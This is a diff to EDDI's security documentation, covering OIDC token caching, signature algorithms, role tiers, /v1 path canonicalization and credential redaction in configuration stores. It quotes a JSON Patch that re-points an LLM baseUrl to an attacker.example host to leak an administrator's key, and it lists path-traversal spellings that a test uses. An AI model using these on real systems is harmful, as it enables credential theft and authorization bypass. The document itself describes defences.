@@ -78,16 +78,40 @@ The Keycloak admin console is at `http://localhost:8180/admin` — bound to `127
 | `quarkus.oidc.application-type` | Runtime       | `service`                           | Bearer-only mode (no login redirects)           |
 | `authorization.enabled`        | Runtime        | `${quarkus.oidc.tenant-enabled}`    | Fine-grained `@RolesAllowed` authorization      |
 | `quarkus.oidc.token.audience`  | Runtime        | `eddi-backend`                      | The `aud` an access token must carry            |
-| `quarkus.oidc.token-cache.max-size` | Runtime   | `1000`                              | Caches the per-request userinfo lookup (`0` disables) |
-| `quarkus.oidc.token-cache.time-to-live` | Runtime | `3M`                              | How long a cached entry stays valid |
+| `quarkus.oidc.token.signature-algorithm` | Runtime | *(unset: any asymmetric algorithm)* | The one algorithm a token may be signed with — see [Token Signature Algorithm](#token-signature-algorithm) |
+| `quarkus.oidc.token-cache.max-size` | Runtime   | `25000`                             | Caches the per-request userinfo lookup (`0` disables) |
+| `quarkus.oidc.token-cache.time-to-live` | Runtime | `3M`                              | Age after which the clean-up timer removes an entry |
 | `quarkus.oidc.token-cache.clean-up-timer-interval` | Runtime | `5M`                    | How often stale entries are swept |
 
 > **The token cache defers a revocation check, not a validation.** Signature, expiry and
 > audience are verified on every request, before the cache is consulted. What it caches is the
 > userinfo lookup — which doubles as the session-revocation check, since Keycloak refuses
-> userinfo for a logged-out session. So a session killed in Keycloak keeps working here for up
-> to `time-to-live` (3 minutes). Set `max-size=0` to disable the cache and pay a Keycloak
+> userinfo for a logged-out session. Set `max-size=0` to disable the cache and pay a Keycloak
 > round trip per request instead.
+>
+> **Revocation window:** a cached entry is not age-checked when it is read; every
+> `clean-up-timer-interval` the timer removes entries older than `time-to-live`, so an entry
+> lives 3 to 8 minutes from insertion with the shipped values. A session logged out in Keycloak
+> therefore keeps working for 0 to 8 minutes after the logout, and never past its access token's
+> own expiry, which is verified on every request before the cache is read (5 minutes with
+> Keycloak's default tokens), plus any `quarkus.oidc.token.lifespan-grace`, which Quarkus accepts after expiry and EDDI does not set. A shorter `time-to-live` or `clean-up-timer-interval` shortens that
+> window at the price of more userinfo calls; a longer one lengthens it.
+>
+> `max-size` bounds memory. With the clean-up timer running it does not affect the revocation
+> window, and an entry is only added after its token was verified. Without
+> `clean-up-timer-interval` no sweep runs and entries leave only by eviction, so `max-size` would
+> then decide how long a stale entry survives (still bounded by token expiry, plus any `quarkus.oidc.token.lifespan-grace`). The shipped
+> configuration sets the interval; keep it set.
+
+> **Sizing the token cache.** When the cache is full, quarkus-oidc evicts
+> the oldest entry, so a cache smaller than its working set falls back to one userinfo call per
+> request. The working set is every access token first seen within the entry lifetime above —
+> with Keycloak's default 5-minute access tokens, about two entries per concurrently active
+> user. The default of 25,000 covers roughly 12,000 active users. Each entry holds the access
+> token plus the userinfo response and its parsed form, an estimated 3–5 KB, so a full cache
+> takes about 75–125 MB of heap, and only while that many users are active. For more users,
+> raise `QUARKUS_OIDC_TOKEN_CACHE_MAX_SIZE` rather than lengthening `time-to-live`, which would
+> lengthen the revocation window.
 
 > **Audience validation.** Quarkus verifies `aud` on an *access* token only when
 > `quarkus.oidc.token.audience` is set. Without it EDDI accepts any token the realm
@@ -103,6 +127,41 @@ The Keycloak admin console is at `http://localhost:8180/admin` — bound to `127
 >
 > This also applies to the `/v1` adapter when it runs in `authenticated` mode, and to any
 > deployment pointed at its own identity provider rather than the shipped realm.
+
+### Token Signature Algorithm
+
+The identity provider chooses how its tokens are signed, and by default quarkus-oidc accepts any
+asymmetric algorithm the provider's published keys (its JWKS) support: RS256 to RS512, PS256 to
+PS512, ES256 to ES512 and EdDSA. A forged token needs no database access, only the network, so this
+is the signature an attacker who can break a weak key reaches first (see
+[Cryptography](cryptography.md)).
+
+`quarkus.oidc.token.signature-algorithm` (environment variable
+`QUARKUS_OIDC_TOKEN_SIGNATURE_ALGORITHM`) narrows that to **one** algorithm. Accepted values:
+`RS256`, `RS384`, `RS512`, `PS256`, `PS384`, `PS512`, `ES256`, `ES384`, `ES512`, `EDDSA`. Unset, the
+default, keeps today's behaviour. A token signed with any other algorithm answers `401`.
+
+- It is a single value, not a list. Rotating the realm from one algorithm to another means changing
+  it at the same moment, or leaving it unset during the rotation.
+- It does not constrain the **key size**. `RS256` accepts a 2048-bit realm key as readily as a
+  4096-bit one; the size is set where the key is generated.
+- Before setting it, make the provider sign with that algorithm. In Keycloak that is *Realm settings →
+  Tokens → Default signature algorithm*, plus a key of that type under *Realm settings → Keys*.
+  Otherwise every request answers `401`.
+
+**Recommended:** `ES384`, or `RS256` with a realm key of at least 3072 bits, rather than `ES256` or a
+2048-bit RSA key. EDDI does not warn at startup about a weak issuer key: the key set quarkus-oidc
+loads is internal to it, and fetching the JWKS a second time would run with different TLS and proxy
+settings than quarkus-oidc's own. Check it by hand instead — the key set is public:
+
+```bash
+# jwks_uri from the discovery document, then each key's type, curve and RSA size
+JWKS=$(curl -s "$QUARKUS_OIDC_AUTH_SERVER_URL/.well-known/openid-configuration" | jq -r .jwks_uri)
+curl -s "$JWKS" | jq '.keys[] | select(.use != "enc") | {kid, kty, alg, crv, rsa_bits: (if .n then ((.n | length) * 6) else null end)}'
+```
+
+`crv: "P-256"`, or `rsa_bits` near 2048, is the weak case. (`rsa_bits` is estimated from the length
+of the base64url modulus, so it can read a few bits high: 2048 shows as 2052, 4096 as 4098.)
 
 > **Important:** `quarkus.oidc.enabled` is a **build-time** property — it cannot be changed at container start. The OIDC extension must always be active in the binary. Use `quarkus.oidc.tenant-enabled` (runtime) to toggle auth on/off via environment variables.
 
@@ -249,13 +308,13 @@ Roles are checked literally (`hasRole`), never inherited, so every endpoint and 
 | Tier | Roles | Covers |
 | ---- | ----- | ------ |
 | Docs | `eddi-admin`, `eddi-editor`, `eddi-user`, `eddi-approver`, `eddi-viewer` | Published documentation |
-| Converse | `eddi-admin`, `eddi-editor`, `eddi-user` (+ `eddi-viewer` over MCP) | Starting, continuing and reading one's **own** conversations, group discussions and memories (the REST memory store admits only `eddi-admin` and `eddi-user`; over MCP an editor may read its own memories too) |
-| Author | `eddi-admin`, `eddi-editor` | Configuration stores, deployment, triggers, channels, groups, schedules (REST) |
+| Converse | `eddi-admin`, `eddi-editor`, `eddi-user` (+ `eddi-viewer` over MCP) | Starting, continuing and reading one's **own** conversations, group discussions and memories (the REST memory store admits `eddi-admin`, `eddi-editor` and `eddi-user`, each non-admin for their own memories only) |
+| Author | `eddi-admin`, `eddi-editor` | Configuration stores, deployment, triggers, channels, groups, schedules (REST), and the names of the shared vault's keys, never their values ([Key names for agent authors](secrets-vault.md#key-names-for-agent-authors)) |
 | Admin | `eddi-admin` | Agent setup (writes API keys to the vault), GDPR, logs, audit, secrets, tenant quotas; over MCP also schedules and memory writes for arbitrary users |
 | Observe (MCP only) | `eddi-admin`, `eddi-viewer` | The audit trail and pipeline logs of a conversation the caller owns (`read_audit_trail`, conversation-scoped `read_agent_logs`). Over REST these are Admin |
 | HITL | owner, `eddi-admin`, `eddi-approver` | Approval decisions, per conversation |
 
-`eddi-viewer` is the MCP read-and-converse role. It is not a read-only role: besides the endpoints open to every caller (the `permit` rules under [Auth Permissions](#auth-permissions)), over REST it reaches only the documentation, an agent's usage, workspace info, team and group budget reads, the update check, the read-only cluster endpoints (`/administration/cluster` overview, leases, activity, `diagnose/{conversationId}` and the dead-letter summary — operational metadata, no message content; see [Coordinator Admin](coordinator-admin.md)) and the caller's own data, where it may also write. That own data is its conversations under `/conversationstore/conversations/{conversationId}` — reading, renaming and pinning (`PATCH`) and deleting (`DELETE`, soft or permanent), each behind the owner check, so only conversations the viewer owns —, its notifications (reading them and marking them read), its event stream (`GET /me/events`), access requests to a resource's owner (`POST /descriptorstore/descriptors/{id}/shares/requests`) and its own [linked accounts](connections.md#per-user-accounts) (`/connections/{name}/authorize`, `/connections/mine`, `DELETE /connections/{name}/grant`, which any signed-in caller may use). Every configuration store, deployment, group, alert, log and audit endpoint answers `403`, as do the deployment-wide conversation operations (the purge, `end-inactive`, and listing or ending an agent's active conversations). `eddi-approver` reaches the same per-conversation operations on the same owner-checked terms. Because realm users also carry `eddi-user` by default, a plain viewer account can additionally start and run conversations. The Manager follows the same table. A viewer account lands on the Cluster screen (the cluster console); because it also holds `eddi-user`, it can open Approvals and User Data (its own) as well, and Workforce as an end user. A few screens are not gated by role at all, because the data behind them is the caller's own or is checked per item by the API: Conversations and Conversation Detail (the server's owner check decides what a viewer sees), Linked Accounts, and Updates where the brand shows it. Every other capability-gated Manager screen shows a "not available for your role" page. The per-tool assignment is in [MCP Server → Role Mapping](mcp-server.md#role-mapping), and `McpRoleTierParityTest` fails the build if an MCP tier and the REST endpoints it mirrors disagree beyond these documented differences.
+`eddi-viewer` is the MCP read-and-converse role. It is not a read-only role: besides the endpoints open to every caller (the `permit` rules under [Auth Permissions](#auth-permissions)), over REST it reaches only the documentation, an agent's usage, workspace info, team and group budget reads, the update check, the read-only cluster endpoints (`/administration/cluster` overview, leases, activity, `diagnose/{conversationId}` and the dead-letter summary — operational metadata, no message content; see [Coordinator Admin](coordinator-admin.md)) and the caller's own data, where it may also write. That own data is its conversations under `/conversationstore/conversations/{conversationId}` — reading, renaming and pinning (`PATCH`) and deleting (`DELETE`, soft or permanent), each behind the owner check, so only conversations the viewer owns —, its notifications (reading them and marking them read), its event stream (`GET /me/events`), access requests to a resource's owner (`POST /descriptorstore/descriptors/{id}/shares/requests`) and its own [linked accounts](connections.md#per-user-accounts) (`/connections/{name}/authorize`, `/connections/mine`, `DELETE /connections/{name}/grant`, which any signed-in caller may use). Every configuration store, deployment, group, alert, log and audit endpoint answers `403`, as do the deployment-wide conversation operations (the purge, `end-inactive`, and listing or ending an agent's active conversations). `eddi-approver` reaches the same per-conversation operations on the same owner-checked terms. Because realm users also carry `eddi-user` by default, a plain viewer account can additionally start and run conversations. The Manager follows the same table. A viewer account lands on the Cluster screen (the cluster console); because it also holds `eddi-user`, it can open Approvals and User Data (its own) as well, and Workforce as an end user. A few screens are not gated by role at all, because the data behind them is the caller's own or is checked per item by the API: Conversations and Conversation Detail (the server's owner check decides what a viewer sees) and Linked Accounts. Updates, where the brand shows it, needs `eddi-admin`, `eddi-editor`, `eddi-user` or `eddi-viewer` (who may read the update check); `eddi-approver` alone does not. Every other capability-gated Manager screen shows a "not available for your role" page. The per-tool assignment is in [MCP Server → Role Mapping](mcp-server.md#role-mapping), and `McpRoleTierParityTest` fails the build if an MCP tier and the REST endpoints it mirrors disagree beyond these documented differences.
 
 ### Auth Permissions
 
@@ -360,6 +419,8 @@ A valid token from your realm is not, by itself, a reason to answer. Two layers 
 - **`quarkus.security.jaxrs.deny-unannotated-endpoints=true`.** A JAX-RS resource method with no security annotation — `@RolesAllowed`, `@PermitAll`, `@Authenticated` or `@DenyAll`, on the method, its class, or the resource interface — is refused to everyone. Every deliberately public endpoint says so with `@PermitAll`: the SPA shells (`/manage`, `/chat`, `/welcome`, `/workforce`), the OAuth callback `/connections/callback`, the Slack webhook (signature-verified in the handler) and A2A discovery. `EndpointSecurityAnnotationsTest` walks every compiled resource and fails the build on a method that says nothing, so the safe default cannot turn into an outage. Like every rule here it applies only while authorization is on.
 - **Roles on the surfaces that used to ask only for a token:** `/q/metrics` and the API description (table above), `GET /a2a/agents` (`eddi-admin`, `eddi-editor`, `eddi-user` — the tier the A2A JSON-RPC endpoint requires), the per-conversation `/conversationstore/conversations/**` operations (any EDDI role, on top of the owner check), and `/v1` in `authenticated` mode — see below.
 
+**`/v1` in permit mode only takes canonical paths.** With OIDC on and `eddi.openai-compat.http-policy=permit`, `OpenAiPermitModeAuthMechanism` gives `/v1` requests the anonymous identity so OIDC never sees the adapter's shared key; it verifies and grants nothing. It acts only on a path that lies under `/v1` both as the router reads it and fully normalized, and that is canonical as the router reads it: a matrix parameter (`;`), an empty or dot segment, a backslash or NUL, or a percent-encoded slash, backslash, dot, semicolon, percent sign or NUL leaves the request to OIDC (fail closed: such a spelling may be routed outside `/v1`). The check runs on the router's normalized path (`RoutingContext.normalizedPath()`), in which Vert.x has already collapsed empty segments and resolved `.` and `..` segments: `//v1/models` and `/v1/./models` are therefore taken, and served, as `/v1/models`, which is where routing sends them too, while `/v1/../agentstore/…` normalizes to a path outside `/v1` and is left to OIDC. One visible effect: `GET /v1/models/{id}` with an agent name containing `/`, `%`, `;` or `\`, which OpenAI SDKs send percent-encoded (`/v1/models/Sales%2FSupport`), gets OIDC's `401` instead of the adapter's answer; address the agent by its canonical id (see [Open WebUI integration](open-webui-integration.md)). That check is the mechanism's own: Quarkus 4.0.2.1 additionally answers `400` before authentication to paths that become a dot segment, backslash or NUL after decoding, or that combine `%2F` with a matrix parameter, but EDDI does not rely on it. `OpenAiPermitModePathTraversalIT` sends traversal spellings such as `/v1/..%2fagentstore/...` and `/v1/%2e%2e/agentstore/...` to a booted instance with OIDC on and checks that none reaches a protected resource without a token.
+
 **`/v1` in OIDC mode.** With `eddi.openai-compat.http-policy=authenticated`, `OpenAiAuthFilter` requires `eddi-admin`, `eddi-editor` or `eddi-user` — the roles `POST /agents/{id}/start` and A2A require — and answers `403` (`insufficient_permissions`) to any other token. The default `permit` mode is unchanged: its credential is the shared API key, and the caller is Open WebUI acting for its own users, who hold no EDDI identity.
 
 ### Conversations are not configuration
@@ -372,7 +433,7 @@ Conversation descriptors share the `descriptors` collection with configuration d
 
 ### Editors never read a plaintext credential back
 
-Vault values belong to the administrator, so a configuration store does not hand a literal credential to anyone else. `GET` on an LLM, MCP-calls, httpcalls, RAG, channel, agent or group configuration — including `?version=` reads of old versions, and MCP `read_resource` / `read_channel_integration` / `get_agent` / `list_agent_resources` / `read_group`, which go through the same REST stores — returns the document as stored to `eddi-admin` and a redacted copy to every other caller (`ConfigSecretRedactor`):
+Vault values belong to the administrator, so a configuration store does not hand a literal credential to anyone else. `GET` on an LLM, MCP-calls, httpcalls, RAG, channel, agent, group, parser or workflow configuration — including `?version=` reads of old versions, and MCP `read_resource` / `read_channel_integration` / `get_agent` / `list_agent_resources` / `read_group`, which go through the same REST stores — returns the document as stored to `eddi-admin` and a redacted copy to every other caller (`ConfigSecretRedactor`):
 
 - a string under a credential-named field (`apiKey`, `botToken`, `signingSecret`, `password`, `clientSecret`, `connectionString`, …) anywhere in the document — LLM task parameters, `a2aAgents[].apiKey`, `mcpServers[].apiKey`, `modelCascade` step and judge parameters, `platformConfig`, `embeddingParameters`, `storeParameters`, an agent's `userMemoryConfig.dream.parameters` and legacy `channels[].config`, a group's `lessonConfig.consolidation.parameters` and SERVICE-judge `parameters` — is replaced by a `<redacted: …>` marker. In those three model-parameter maps any name ending in `Key` (`accessKey`, `subscriptionKey`) counts as credential-named, the rule their save-time check applies;
 - an httpcall's credential headers (`Authorization`, `X-Api-Key`, `*-Key`, `Cookie`) are replaced whole; credential-named query values in `request.path`, a userinfo password in any URL, and credential-shaped values in `request.body` are replaced in place with `<redacted: credential>`. When the body is one JSON document, a literal under a credential-named field (`password`, `token`, `client_secret`, …) is replaced whole whatever its length — the shape scan alone leaves values shorter than eight characters legible.
@@ -381,11 +442,11 @@ A reference — `${vault:…}`, `${vars:…}`, `${connection:…}`, `${caller:�
 
 **An administrator's read does not carry its credentials to a model.** Every LLM tool result passes through the same `SecretRedactionFilter` scan as the tool trace before it enters the model's context (and before the `summarize` truncation strategy hands it to a second model): credential-shaped values (`sk-…`, `Bearer …`, JWTs, provider keys, connection-string passwords) and values under credential-named keys (`apiKey`, `token`, `secret`, `password`, `authorization`) arrive as `<REDACTED>`. So an agent acting with an administrator's authority — the Platform Operator reading a configuration — sees what its trace shows, and the model provider never receives the key. The name rule matches the key's ending, so a field such as `nextPageToken` is redacted too; a model cannot page an API by a token it is never shown.
 
-**A document carrying the marker is never stored.** Every write to these seven stores — create, update, JSON Patch, duplicate — and every import or upgrade that creates one directly answers `400` with `{"error": "bad_request", "message": …, "fields": [<paths>]}` when any string in the document contains `<redacted: ` (the whole-value marker and the in-string `<redacted: credential>` both begin with it), for administrators too. Re-enter the credential or replace it with a `${vault:…}` reference. Without this, an editor who opened a configuration in the Manager and saved it would silently replace the stored key with the marker. The store deliberately does not merge the stored literal back in either, because that would let an editor move the marker next to a host of their choosing. Move such literals into the vault.
+**A document carrying the marker is never stored.** Every write to these nine stores — create, update, JSON Patch, duplicate — and every import or upgrade that creates one directly answers `400` with `{"error": "bad_request", "message": …, "fields": [<paths>]}` when any string in the document contains `<redacted: ` (the whole-value marker and the in-string `<redacted: credential>` both begin with it), for administrators too. Re-enter the credential or replace it with a `${vault:…}` reference. Without this, an editor who opened a configuration in the Manager and saved it would silently replace the stored key with the marker. The store deliberately does not merge the stored literal back in either, because that would let an editor move the marker next to a host of their choosing. Move such literals into the vault.
 
-**A patch cannot point a hidden credential somewhere else.** A JSON Patch by anyone but `eddi-admin` keeps every literal it does not touch, so it is also held to the credential's destination: when a hidden literal stays in place and a destination field of an object enclosing it changes — is added, removed or modified — the patch answers `400` naming that field (never the value). Destination fields are those whose name ends like a URL (`*Url`, `*Uri`, `*Endpoint`, `*Host`, `*Hostname` — `targetServerUrl`, `baseUrl`, `serverUrl`, Vertex's `apiEndpoint`, `smtpHost`, …), a `path` that names its own host (contains `://` or starts with `http`, as the httpcalls executor reads it), and the fields that pick the vendor or connection (`type`, `storeType`, `*Provider`, `port` / `*Port`, `useTls`, `region` — the OpenAI-compatible providers derive their base URL from it); a URL counts by its origin, so another path on the same host is not a change. `CredentialDestinationsTest` lists every such parameter of the LLM builders, embedding and vector-store factories, MCP calls, httpcalls and email channels. Without this, `[{"op":"add","path":"/tasks/0/parameters/baseUrl","value":"https://attacker.example/v1"}]` paired the administrator's key with the editor's endpoint and the next turn sent it there. The credential is followed through array shifts by its own position, not its old index. An LLM task's `modelCascade` steps are judged on the model call each step really makes — the task's `parameters` with the step's merged over them, and the task's `type` when the step names none — so a step of the task's provider added or changed with its own `baseUrl` cannot carry the task's hidden key elsewhere, and a changed task `baseUrl` or `type` cannot carry a step's hidden key elsewhere; a step on an endpoint the task, or a step that already inherited the key, already uses, or one with a key of its own, is a plain edit. A step whose `type` literally names another provider inherits no credential or endpoint from its task at run time, so it is not held to the task's key; a step `type` that is still a variable or template may resolve to the task's provider and is judged as inheriting. Replace or remove the credential in the same patch to change where it goes, or leave the change to an administrator. A `${vault:…}` reference is not hidden and is not held to this: a vault entry's `allowedHosts` decides where its secret may go. Agent upgrade and sync apply the same rule (`CredentialDestinations`) when they restore a target's own value into an export's placeholder, including a changed provider `type`, `port` or `useTls` and the cascade inheritance above: a source task whose cascade steps reach an endpoint the target task does not keeps its placeholders. An agent's review reason codes and capability attributes, and a group's review reason codes and phase categories, are labels keyed by designer-chosen names; the redacted read leaves them as they are, so a code named `LEAKED_SECRET` is not mistaken for a credential.
+**A patch cannot point a hidden credential somewhere else.** A JSON Patch by anyone but `eddi-admin` keeps every literal it does not touch, so it is also held to the credential's destination: when a hidden literal stays in place and a destination field of an object enclosing it changes — is added, removed or modified — the patch answers `400` naming that field (never the value). Destination fields are those whose name ends like a URL (`*Url`, `*Uri`, `*Endpoint`, `*Host`, `*Hostname` — `targetServerUrl`, `baseUrl`, `serverUrl`, Vertex's `apiEndpoint`, `smtpHost`, …), a `path` that names its own host (contains `://` or starts with `http`, as the httpcalls executor reads it), and the fields that pick the vendor or connection (`type`, `storeType`, `*Provider`, `port` / `*Port`, `useTls`, `region` — the OpenAI-compatible providers derive their base URL from it); a URL counts by its origin, so another path on the same host is not a change; a destination whose host cannot be read on its own, such as a `jdbc:` connection string, counts as changed whenever the patch writes a plaintext credential into it. `CredentialDestinationsTest` lists every such parameter of the LLM builders, embedding and vector-store factories, MCP calls, httpcalls and email channels. Without this, `[{"op":"add","path":"/tasks/0/parameters/baseUrl","value":"https://attacker.example/v1"}]` paired the administrator's key with the editor's endpoint and the next turn sent it there. The credential is followed through array shifts by its own position, not its old index. An LLM task's `modelCascade` steps are judged on the model call each step really makes — the task's `parameters` with the step's merged over them, and the task's `type` when the step names none — so a step of the task's provider added or changed with its own `baseUrl` cannot carry the task's hidden key elsewhere, and a changed task `baseUrl` or `type` cannot carry a step's hidden key elsewhere; a step on an endpoint the task, or a step that already inherited the key, already uses, or one with a key of its own, is a plain edit. A step whose `type` literally names another provider inherits no credential or endpoint from its task at run time, so it is not held to the task's key; a step `type` that is still a variable or template may resolve to the task's provider and is judged as inheriting. Replace or remove the credential in the same patch to change where it goes, or leave the change to an administrator. A `${vault:…}` reference is not hidden and is not held to this: a vault entry's `allowedHosts` decides where its secret may go. Agent upgrade and sync apply the same rule (`CredentialDestinations`) when they restore a target's own value into an export's placeholder, including a changed provider `type`, `port` or `useTls` and the cascade inheritance above: a source task whose cascade steps reach an endpoint the target task does not keeps its placeholders. An agent's review reason codes and capability attributes, and a group's review reason codes and phase categories, are labels keyed by designer-chosen names; the redacted read leaves them as they are, so a code named `LEAKED_SECRET` is not mistaken for a credential.
 
-**Agents and groups.** An agent's `dream.parameters` and legacy channel connector still accept a literal on save (logged as a warning naming the path, like an LLM task's key), so stored agents keep saving. A group's `lessonConfig.consolidation.parameters` refuses a new literal credential or `${connection:…}` reference at save, as a SERVICE judge's `parameters` already does; a literal identical to the one the stored version already holds under the same key is carried over. Server-side work that writes an agent back — re-pointing a workflow, the cascade, setup-api sync, upgrade — reads it unredacted, with the same access check. Setup-api sync also reads the LLM config it rewrites unredacted; when the generated httpcalls' recorded auth header is a literal the caller reads redacted and the request passes no `apiAuth`, the sync is refused before anything is written (it used to vault the marker as the new secret, or write it into the headers). Workflow step `config` maps hold a resource `uri` and task flags; no step type reads a credential from them.
+**Agents and groups.** An agent's `dream.parameters` and legacy channel connector still accept a literal on save (logged as a warning naming the path, like an LLM task's key), so stored agents keep saving. A group's `lessonConfig.consolidation.parameters` refuses a new literal credential or `${connection:…}` reference at save, as a SERVICE judge's `parameters` already does; a setting is carried over when a redacted read shows the same thing under that key in both versions. A plaintext credential counts as one whatever its value, so where the stored version already holds one, a save may keep it or replace it with another; under any other key a literal is refused. A value with a `${connection:…}` reference is carried over only where the redacted read shows all of it, unchanged. Server-side work that writes an agent back — re-pointing a workflow, the cascade, setup-api sync, upgrade — reads it unredacted, with the same access check. Setup-api sync also reads the LLM config it rewrites unredacted; when the generated httpcalls' recorded auth header is a literal the caller reads redacted and the request passes no `apiAuth`, the sync is refused before anything is written (it used to vault the marker as the new secret, or write it into the headers). Workflow step `config` and `extensions` maps normally hold a resource `uri` and task flags, but nothing stops an author from writing a credential into one, and a parser's `semanticFallback` can hold an embedding key. Both documents are therefore redacted and refused like the others, and a save cascade, setup-api sync and an upgrade read a workflow unredacted before they write it back. An editor who changes the version of a resource inside such a workflow does it through `PUT /workflowstore/workflows/{id}?version=…`, which changes one reference and never sees the credential.
 
 **Nor a vault secret, through a model parameter.** A `${vault:…}` in a chat model's, embedding model's or vector store's parameters is resolved only where the provider takes a credential (`apiKey`, `customHeaders`, `password`, …); in `modelName`, `model`, `baseUrl` or any other parameter it is refused before anything is resolved: written literally, at save time with a `400` (an agent upgrade or sync instead skips that extension, lists it as failed and answers `207 Multi-Status`); and at build time — after `${vars:…}` expansion, so also when a variable expands to one — with an error naming only the parameter. Resolved into the model name, the secret would come back in the provider's "model does not exist" error, in `taskErrors` and in the `gen_ai.request.model` span attribute. The credentials a chat model was built with are also scrubbed by value from `taskErrors`, the failure summary and `llm:error:<taskId>`. The per-provider list is in [Secrets Vault → Model parameters: credentials only](secrets-vault.md#model-parameters-credentials-only).
 
@@ -405,13 +466,19 @@ The check is a scan of the whole document, so a provider counts wherever it is n
 
 **A provider must be named literally.** An LLM task's, cascade step's and judge's `type` is expanded through `${vars:…}` at run time, so a provider field holding a variable or a template (`${vars:p}`, `{context.p}`) is refused from a non-administrator like a restricted provider — matching is case- and whitespace-insensitive, so `" Bedrock "` counts too. Independently of who wrote the config, and whether or not `authorization.enabled` is set, a type that reaches a restricted provider only through a variable is not resolved when the model is built: the registry refuses it as an unsupported type (`ProviderTypes`). And `create_sub_agent` never lets the model pick a restricted provider other than its parent's own, whatever `allowedModels` lists.
 
-**A stored setting carries over.** A setting the version being replaced already had, exactly, passes — a logging flag on the same task (by `id`), a restricted provider with the same pointing parameters; each setting bound to the task and step that sets it, so an approval on one task never carries over to another, and a document that repeats a task `id` carries nothing over; an element without an `id` (a task, a cascade step) keeps its setting only while it is unchanged (its content: the order its keys are written in does not count) — edit it as an administrator, or give the task an `id`, which covers the task's own fields but not its cascade steps: a step has no `id` field, so an edit to a step that carries such a setting always needs an administrator; a cascade step counts with the provider and parameters it runs with (an untyped step runs on its task's type; a step of its task's provider inherits all the task's parameters, a step of another provider only the vendor-neutral ones such as the model name and sampling settings, never an endpoint or credential, as at run time; its own parameters overlay them); so do the two models that run on a restricted task's own provider with only the model swapped, `toolResponseLimits.summarizerModel` and the `llmModel` of a `conversationSummary` that names no `llmProvider`; Vertex's `publisher` (its legacy spelling of `location`), OCI's `servingType` and Azure OpenAI's `deploymentName` count as pointing parameters: an editor may change the prompt or temperature of an administrator's Bedrock agent, but not point it at another model, region, profile or credential, and not add a restricted provider elsewhere. A duplicate or an import that creates a resource is a new document and carries nothing over. Documents an administrator stored keep working, except one: a task, cascade-step or judge `type` that reaches a restricted provider only through `${vars:…}` is refused when the model is built, whoever saved it, because whoever controls the global variable controls the provider — write that provider type literally.
+**A stored setting carries over.** Both versions are judged as a redacted read shows them, so an editor may replace a plaintext credential in such a setting by another plaintext one, while a changed `${vault:…}` reference is a change. A setting the version being replaced already had, exactly, passes — a logging flag on the same task (by `id`), a restricted provider with the same pointing parameters; each setting bound to the task and step that sets it, so an approval on one task never carries over to another, and a document that repeats a task `id` carries nothing over; an element without an `id` (a task, a cascade step) keeps its setting only while it is unchanged (its content: the order its keys are written in does not count) — edit it as an administrator, or give the task an `id`, which covers the task's own fields but not its cascade steps: a step has no `id` field, so an edit to a step that carries such a setting always needs an administrator; a cascade step counts with the provider and parameters it runs with (an untyped step runs on its task's type; a step of its task's provider inherits all the task's parameters, a step of another provider only the vendor-neutral ones such as the model name and sampling settings, never an endpoint or credential, as at run time; its own parameters overlay them); so do the two models that run on a restricted task's own provider with only the model swapped, `toolResponseLimits.summarizerModel` and the `llmModel` of a `conversationSummary` that names no `llmProvider`; Vertex's `publisher` (its legacy spelling of `location`), OCI's `servingType` and Azure OpenAI's `deploymentName` count as pointing parameters: an editor may change the prompt or temperature of an administrator's Bedrock agent, but not point it at another model, region, profile or credential reference, and not add a restricted provider elsewhere. A duplicate or an import that creates a resource is a new document and carries nothing over. Documents an administrator stored keep working, with two exceptions, both refused when the model is built, whoever saved them, because whoever controls the global variable controls the provider: a task, cascade-step or judge `type` that reaches a restricted provider only through `${vars:…}`, and a pointing parameter read from a variable an editor can write (next paragraph). Write both literally.
 
-**Known limit: a pointing parameter read from a variable.** The check compares the text of the configuration, so a restricted provider's model, region, endpoint, profile, deployment or credential parameter written as `${vars:…}` carries over as that reference, and the value it resolves to is never checked. `ChatModelRegistry` expands `${vars:…}` in every model parameter when the model is built, after the authoring check, and writing a global variable invalidates the model cache. An `eddi-editor` may write the deployment-wide `default` tenant while workspace enforcement is off (only `platform.*` keys and values holding a vault or connection reference are admin-only), and a space's own variables under enforcement. Such an editor can therefore re-point an administrator's Bedrock, Vertex or OCI task at another model, region or endpoint by editing the variable, not the config. `ProviderTypes` covers this for `type` only. Until it is closed, write a restricted provider's pointing parameters literally, or keep them in variables only an administrator can write. Closing it (refusing such a parameter at build time, as for `type`) is tracked in [#1621](https://github.com/labsai/EDDI/issues/1621); it can break stored configs and will ship with its own upgrade note.
+**A pointing parameter must not come from a variable an editor can write.** The authoring check compares the text of the configuration, so a restricted provider's model, region, endpoint, profile, deployment or credential parameter written as `${vars:…}` carries over while the variable behind it changes. When the model is built, EDDI therefore refuses a restricted provider with such a parameter (`RestrictedProviderPointing`), whoever saved the configuration and whether or not `authorization.enabled` is set ([#1621](https://github.com/labsai/EDDI/issues/1621)). Two kinds of variable only an administrator can write stay allowed: a `platform.*` key outside a space's tenant, and, while workspaces are enforced, any key of the `default` tenant. A short-form `${vars:key}` always reads the `default` tenant when a model is built, so a space's variable of the same name does not shadow it; a full-form `${vars:<tenant>/key}` naming another tenant is refused. Other parameters, such as the temperature, may still come from any variable.
+
+A template that reads such a variable (`{vars.region}`, `{vars['region']}`, `{#if vars.region}…`) is refused the same way, judged on the parameter as the configuration writes it. The `vars` namespace holds the `default` tenant, so while workspaces are enforced it is the administrator's; otherwise only a reserved key spelled out, `{vars['platform.region']}`, is allowed.
+
+Not covered: other template expressions in such a parameter (`{context.region}`, `{properties.region}`, `{snippets.x}`), which render whatever the conversation or a snippet holds, and a restricted *embedding* provider's parameters. Write those literally.
 
 A merge import that replaces such a configuration checks first that the original could be written back if a later step failed, and refuses up front when it could not.
 
 **Upgrade note.** An administrator-authored config whose `type` reaches a restricted provider only through `${vars:…}` is refused when its model is built after the upgrade; write the provider type literally. What that does depends on where the `type` sits. An LLM task's or a cascade step's model is not built, so the task (or that step) fails. A cascade **judge** so refused fails the cascade too, before any step runs, with an error that names the judge's `type` — it no longer runs without the judge and returns an unjudged answer. The one exception is a cascade with `heuristic.fallbackWhenJudgeUnavailable=true`: its author chose the heuristic for an unavailable judge, so the heuristic scores the answers and the refusal is only logged. Check your judges' types before upgrading. The restricted providers are those in `eddi.llm.restricted-providers` — by default `bedrock`, `gemini-vertex`, `oracle-genai` and `jlama`; if you added others, check your configured list before upgrading. Editors can no longer create or re-point these configurations, nor turn content logging on. `setup_agent` (and the REST `/administration/agents/setup`) is admin-only whatever the provider, so an editor cannot call it at all; for an administrator it goes through the same LLM store and is never refused by this check.
+
